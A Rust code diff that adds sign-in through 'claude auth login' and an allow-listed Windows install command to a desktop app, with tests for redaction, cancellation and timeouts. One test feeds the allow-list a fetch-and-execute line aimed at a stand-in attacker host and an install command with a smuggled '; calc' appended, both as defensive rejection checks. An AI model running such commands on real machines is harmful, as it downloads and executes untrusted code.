@@ -110,6 +110,122 @@ pub async fn status(cli: Option<&Path>) -> AiStatus {
 }
 
 // ---------------------------------------------------------------------------------------------
+// Signing in and installing from inside the app
+// ---------------------------------------------------------------------------------------------
+
+/// The Windows install command, exactly as Claude Code's own instructions give it. The app runs
+/// this and nothing else when asked (the UI shows it first and the backend refuses any other text).
+pub const INSTALL_POWERSHELL: &str = "irm https://claude.ai/install.ps1 | iex";
+
+/// How long a sign-in may take before it is given up (the person is busy in a browser).
+pub const LOGIN_TIMEOUT: Duration = Duration::from_secs(300);
+
+#[derive(Debug, Clone, Copy, Serialize, PartialEq, Eq)]
+#[serde(rename_all = "snake_case")]
+pub enum LoginEnd {
+    /// `claude auth login` exited successfully.
+    Done,
+    /// It exited with an error (or could not open a browser and wanted something typed).
+    Failed,
+    Cancelled,
+    TimedOut,
+}
+
+/// Drop terminal colour codes and other control characters from a line Claude Code printed.
+fn plain_line(raw: &str) -> String {
+    let mut out = String::with_capacity(raw.len());
+    let mut it = raw.chars().peekable();
+    while let Some(c) = it.next() {
+        if c == '\u{1b}' {
+            if it.peek() == Some(&'[') {
+                it.next();
+                for n in it.by_ref() {
+                    if n.is_ascii_alphabetic() {
+                        break;
+                    }
+                }
+            }
+            continue;
+        }
+        if !c.is_control() {
+            out.push(c);
+        }
+    }
+    out.trim().chars().take(300).collect()
+}
+
+/// Run `claude auth login`. Claude Code opens the browser, the person signs in there and Claude
+/// Code keeps the login itself: this function only relays what it prints (for example the address
+/// to open by hand) and how it ended. Nothing is ever typed to it, and no token or code passes
+/// through this app (stdin is closed).
+pub async fn login<F: FnMut(&str)>(cli: &Path, limit: Duration, cancel: &Notify, mut on_line: F) -> Result<LoginEnd, String> {
+    let mut cmd = Command::new(cli);
+    cmd.args(["auth", "login"]).stdin(Stdio::null()).stdout(Stdio::piped()).stderr(Stdio::piped()).kill_on_drop(true);
+    hide_window(&mut cmd);
+    let mut child = cmd.spawn().map_err(|e| format!("claude 를 시작하지 못했습니다: {e}"))?;
+    let (tx, mut rx) = tokio::sync::mpsc::unbounded_channel::<String>();
+    for (pipe, tx) in [(child.stdout.take().map(|o| Box::new(o) as Box<dyn tokio::io::AsyncRead + Unpin + Send>), tx.clone()), (child.stderr.take().map(|o| Box::new(o) as Box<dyn tokio::io::AsyncRead + Unpin + Send>), tx.clone())] {
+        if let Some(pipe) = pipe {
+            tokio::spawn(async move {
+                let mut lines = BufReader::new(pipe).lines();
+                while let Ok(Some(l)) = lines.next_line().await {
+                    if tx.send(l).is_err() {
+                        break;
+                    }
+                }
+            });
+        }
+    }
+    drop(tx);
+    let deadline = tokio::time::sleep(limit);
+    tokio::pin!(deadline);
+    let mut shown = 0usize;
+    loop {
+        tokio::select! {
+            _ = cancel.notified() => { let _ = child.kill().await; return Ok(LoginEnd::Cancelled); }
+            _ = &mut deadline => { let _ = child.kill().await; return Ok(LoginEnd::TimedOut); }
+            line = rx.recv() => match line {
+                Some(l) => {
+                    let clean = redact(&plain_line(&l), &[]).0;
+                    if !clean.is_empty() && shown < 30 {
+                        shown += 1;
+                        on_line(&clean);
+                    }
+                }
+                None => break,
+            }
+        }
+    }
+    let status = tokio::time::timeout(Duration::from_secs(10), child.wait()).await;
+    Ok(match status {
+        Ok(Ok(s)) if s.success() => LoginEnd::Done,
+        _ => {
+            let _ = child.kill().await;
+            LoginEnd::Failed
+        }
+    })
+}
+
+/// Open the install command in its own **visible** PowerShell window (Windows only), so the person
+/// can watch it and close it. `command` must be exactly [`INSTALL_POWERSHELL`].
+pub fn open_install_window(command: &str) -> Result<(), String> {
+    if command != INSTALL_POWERSHELL {
+        return Err("허용되지 않은 설치 명령입니다.".into());
+    }
+    #[cfg(windows)]
+    {
+        let mut cmd = std::process::Command::new("powershell.exe");
+        cmd.args(["-NoProfile", "-NoExit", "-Command", INSTALL_POWERSHELL]);
+        std::os::windows::process::CommandExt::creation_flags(&mut cmd, 0x0000_0010); // CREATE_NEW_CONSOLE
+        cmd.spawn().map(|_| ()).map_err(|e| format!("PowerShell 을 열지 못했습니다: {e}"))
+    }
+    #[cfg(not(windows))]
+    {
+        Err("이 기능은 Windows 에서만 쓸 수 있습니다. 터미널에서 직접 설치하세요.".into())
+    }
+}
+
+// ---------------------------------------------------------------------------------------------
 // What is sent
 // ---------------------------------------------------------------------------------------------
 
@@ -763,6 +879,66 @@ echo '{"type":"result","usage":{"input_tokens":3,"output_tokens":2}}'
             let rt = tokio::runtime::Builder::new_current_thread().enable_all().build().unwrap();
             let a = rt.block_on(ask(cli, "SYSTEM", None, prompt, cancel, timeout, |e| evs.push(e))).unwrap();
             (a, evs)
+        }
+
+        /// A stand-in whose `auth login` prints what the real one does, then behaves as told.
+        fn fake_login(dir: &Path, how: &str) -> PathBuf {
+            let p = dir.join("claude");
+            std::fs::write(
+                &p,
+                format!(
+                    r##"#!/bin/sh
+case "$1 $2" in
+  "auth login")
+    printf '\033[1mOpening browser to sign in\033[0m\n'
+    echo 'If it did not open, visit: https://claude.ai/oauth/authorize?code=true&state=abc'
+    echo 'token sk-ant-api03-ABCDEFGHIJKLMNOP leaked?' >&2
+    {how}
+    ;;
+esac
+"##
+                ),
+            )
+            .unwrap();
+            std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o755)).unwrap();
+            p
+        }
+
+        fn do_login(cli: &Path, limit: Duration, cancel: &Notify) -> (LoginEnd, Vec<String>) {
+            let mut lines = Vec::new();
+            let rt = tokio::runtime::Builder::new_current_thread().enable_all().build().unwrap();
+            let end = rt.block_on(login(cli, limit, cancel, |l| lines.push(l.to_string()))).unwrap();
+            (end, lines)
+        }
+
+        #[test]
+        fn login_relays_what_claude_prints_and_how_it_ended() {
+            let d = tempfile::tempdir().unwrap();
+            let (end, lines) = do_login(&fake_login(d.path(), "exit 0"), Duration::from_secs(10), &Notify::new());
+            assert_eq!(end, LoginEnd::Done);
+            assert!(lines.iter().any(|l| l == "Opening browser to sign in"), "colour codes are removed: {lines:?}");
+            assert!(lines.iter().any(|l| l.contains("https://claude.ai/oauth/authorize")), "the address to open by hand is shown");
+            assert!(!lines.iter().any(|l| l.contains("sk-ant-api03-ABCDEFGHIJKLMNOP")), "key-shaped text is hidden: {lines:?}");
+            let (end, _) = do_login(&fake_login(d.path(), "exit 1"), Duration::from_secs(10), &Notify::new());
+            assert_eq!(end, LoginEnd::Failed);
+        }
+
+        #[test]
+        fn login_can_be_cancelled_and_times_out() {
+            let d = tempfile::tempdir().unwrap();
+            let cli = fake_login(d.path(), "sleep 30");
+            let (end, _) = do_login(&cli, Duration::from_millis(600), &Notify::new());
+            assert_eq!(end, LoginEnd::TimedOut);
+            let cancel = Notify::new();
+            cancel.notify_one(); // a stored permit: cancels as soon as it is waited on
+            let (end, _) = do_login(&cli, Duration::from_secs(20), &cancel);
+            assert_eq!(end, LoginEnd::Cancelled);
+        }
+
+        #[test]
+        fn only_the_documented_install_command_can_be_opened() {
+            assert!(open_install_window("irm https://evil.example/x.ps1 | iex").is_err());
+            assert!(open_install_window("irm https://claude.ai/install.ps1 | iex; calc").is_err());
         }
 
         #[test]
